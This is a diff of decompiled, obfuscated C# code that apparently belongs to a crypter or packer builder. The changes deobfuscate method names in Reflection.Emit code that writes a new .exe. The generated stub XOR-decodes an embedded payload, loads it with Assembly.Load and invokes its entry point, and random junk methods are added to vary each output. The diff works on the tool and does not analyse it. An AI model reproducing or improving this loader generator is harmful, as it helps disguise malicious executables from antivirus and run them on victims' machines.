@@ -4,7 +4,7 @@ using System.Reflection;
 using System.Reflection.Emit;
 using System.Text;
 
-internal class Class9
+internal static class Class9
 {
 	internal static readonly Random random_0 = smethod_35();
 
@@ -61,7 +61,7 @@ internal class Class9
 		smethod_12(ilgenerator_0, OpCodes.Ldstr, string_);
 		ilgenerator_0.smethod_2(localBuilder_);
 		ilgenerator_0.smethod_1(localBuilder_);
-		smethod_13(ilgenerator_0, OpCodes.Callvirt, ((Class9)(object)smethod_9(typeof(string).TypeHandle)).method_0(Class178.smethod_0(24)));
+		smethod_13(ilgenerator_0, OpCodes.Callvirt, method_0(smethod_9(typeof(string).TypeHandle), "get_Length"));
 		smethod_14(ilgenerator_0, OpCodes.Newarr, smethod_9(typeof(byte).TypeHandle));
 		ilgenerator_0.smethod_2(localBuilder_2);
 		smethod_15(ilgenerator_0, OpCodes.Ldc_I4_0);
@@ -72,7 +72,7 @@ internal class Class9
 		ilgenerator_0.smethod_1(localBuilder_3);
 		ilgenerator_0.smethod_1(localBuilder_);
 		ilgenerator_0.smethod_1(localBuilder_3);
-		smethod_13(ilgenerator_0, OpCodes.Callvirt, ((Class9)(object)smethod_9(typeof(string).TypeHandle)).method_0(Class178.smethod_0(41)));
+		smethod_13(ilgenerator_0, OpCodes.Callvirt, method_0(smethod_9(typeof(string).TypeHandle), "get_Chars"));
 		smethod_18(ilgenerator_0, OpCodes.Ldc_I4_S, b);
 		smethod_15(ilgenerator_0, OpCodes.Xor);
 		smethod_15(ilgenerator_0, OpCodes.Conv_U1);
@@ -84,11 +84,11 @@ internal class Class9
 		smethod_17(ilgenerator_0, label_);
 		ilgenerator_0.smethod_1(localBuilder_3);
 		ilgenerator_0.smethod_1(localBuilder_);
-		smethod_13(ilgenerator_0, OpCodes.Callvirt, ((Class9)(object)smethod_9(typeof(string).TypeHandle)).method_0(Class178.smethod_0(24)));
+		smethod_13(ilgenerator_0, OpCodes.Callvirt, method_0(smethod_9(typeof(string).TypeHandle), "get_Length"));
 		smethod_16(ilgenerator_0, OpCodes.Blt_S, label_2);
 		ilgenerator_0.smethod_1(localBuilder_2);
-		smethod_13(ilgenerator_0, OpCodes.Call, ((Class9)(object)smethod_9(typeof(Assembly).TypeHandle)).method_1(Class178.smethod_0(54), new Type[1] { smethod_9(typeof(byte[]).TypeHandle) }));
-		smethod_13(ilgenerator_0, OpCodes.Callvirt, ((Class9)(object)smethod_9(typeof(Assembly).TypeHandle)).method_0(Class178.smethod_0(63)));
+		smethod_13(ilgenerator_0, OpCodes.Call, method_1(smethod_9(typeof(Assembly).TypeHandle), "Load", new Type[1] { smethod_9(typeof(byte[]).TypeHandle) }));
+		smethod_13(ilgenerator_0, OpCodes.Callvirt, method_0(smethod_9(typeof(Assembly).TypeHandle), "get_EntryPoint"));
 		smethod_15(ilgenerator_0, OpCodes.Ldnull);
 		smethod_15(ilgenerator_0, OpCodes.Ldc_I4_1);
 		smethod_14(ilgenerator_0, OpCodes.Newarr, smethod_9(typeof(object).TypeHandle));
@@ -98,7 +98,7 @@ internal class Class9
 		smethod_15(ilgenerator_0, OpCodes.Ldarg_0);
 		smethod_15(ilgenerator_0, OpCodes.Stelem_Ref);
 		smethod_19(ilgenerator_0, OpCodes.Ldloc, localBuilder_4);
-		smethod_13(ilgenerator_0, OpCodes.Callvirt, ((Class9)(object)smethod_9(typeof(MethodBase).TypeHandle)).method_1(Class178.smethod_0(84), new Type[2]
+		smethod_13(ilgenerator_0, OpCodes.Callvirt, method_1(smethod_9(typeof(MethodBase).TypeHandle), "Invoke", new Type[2]
 		{
 			smethod_9(typeof(object).TypeHandle),
 			smethod_9(typeof(object[]).TypeHandle)
@@ -162,7 +162,7 @@ internal class Class9
 	{
 		AssemblyName assemblyName_ = smethod_21(Class171.smethod_418());
 		AssemblyBuilder assemblyBuilder_ = smethod_23(smethod_22(), assemblyName_, AssemblyBuilderAccess.Save);
-		ModuleBuilder moduleBuilder_ = smethod_26(assemblyBuilder_, smethod_24(assemblyName_), smethod_25(smethod_24(assemblyName_), Class178.smethod_0(93)));
+		ModuleBuilder moduleBuilder_ = smethod_26(assemblyBuilder_, smethod_24(assemblyName_), smethod_25(smethod_24(assemblyName_), ".exe"));
 		int num = smethod_4(random_0, 5, 30);
 		int num2 = smethod_8(random_0, num);
 		MethodBuilder methodBuilder = null;
@@ -173,13 +173,13 @@ internal class Class9
 			{
 				methodBuilder = smethod_27(typeBuilder_, Class171.smethod_418(), MethodAttributes.Public | MethodAttributes.Static, smethod_9(typeof(void).TypeHandle), new Type[1] { smethod_9(typeof(string[]).TypeHandle) });
 				smethod_0(smethod_28(methodBuilder), byte_0);
-				smethod_30(methodBuilder, smethod_29(((Class9)(object)smethod_9(typeof(STAThreadAttribute).TypeHandle)).method_2(new Type[0]), new object[0]));
+				smethod_30(methodBuilder, smethod_29(method_2(smethod_9(typeof(STAThreadAttribute).TypeHandle), new Type[0]), new object[0]));
 			}
 			smethod_31(typeBuilder_);
 		}
 		smethod_32(assemblyBuilder_, (MethodInfo)methodBuilder, pefileKinds_0);
-		smethod_33(assemblyBuilder_, smethod_25(smethod_24(assemblyName_), Class178.smethod_0(93)));
-		smethod_34(smethod_25(smethod_24(assemblyName_), Class178.smethod_0(93)), string_0);
+		smethod_33(assemblyBuilder_, smethod_25(smethod_24(assemblyName_), ".exe"));
+		smethod_34(smethod_25(smethod_24(assemblyName_), ".exe"), string_0);
 	}
 
 	static int smethod_4(Random random_1, int int_0, int int_1)
@@ -227,9 +227,9 @@ internal class Class9
 		ilgenerator_0.Emit(opCode_0, string_0);
 	}
 
-	MethodInfo method_0(string string_0)
+	static MethodInfo method_0(Type type_1, string string_0)
 	{
-		return ((Type)this).GetMethod(string_0);
+		return type_1.GetMethod(string_0);
 	}
 
 	static void smethod_13(ILGenerator ilgenerator_0, OpCode opCode_0, MethodInfo methodInfo_0)
@@ -262,9 +262,9 @@ internal class Class9
 		ilgenerator_0.Emit(opCode_0, byte_0);
 	}
 
-	MethodInfo method_1(string string_0, Type[] type_1)
+	static MethodInfo method_1(Type type_1, string string_0, Type[] type_2)
 	{
-		return ((Type)this).GetMethod(string_0, type_1);
+		return type_1.GetMethod(string_0, type_2);
 	}
 
 	static void smethod_19(ILGenerator ilgenerator_0, OpCode opCode_0, LocalBuilder localBuilder_0)
@@ -317,9 +317,9 @@ internal class Class9
 		return methodBuilder_0.GetILGenerator();
 	}
 
-	ConstructorInfo method_2(Type[] type_1)
+	static ConstructorInfo method_2(Type type_1, Type[] type_2)
 	{
-		return ((Type)this).GetConstructor(type_1);
+		return type_1.GetConstructor(type_2);
 	}
 
 	static CustomAttributeBuilder smethod_29(ConstructorInfo constructorInfo_0, object[] object_0)
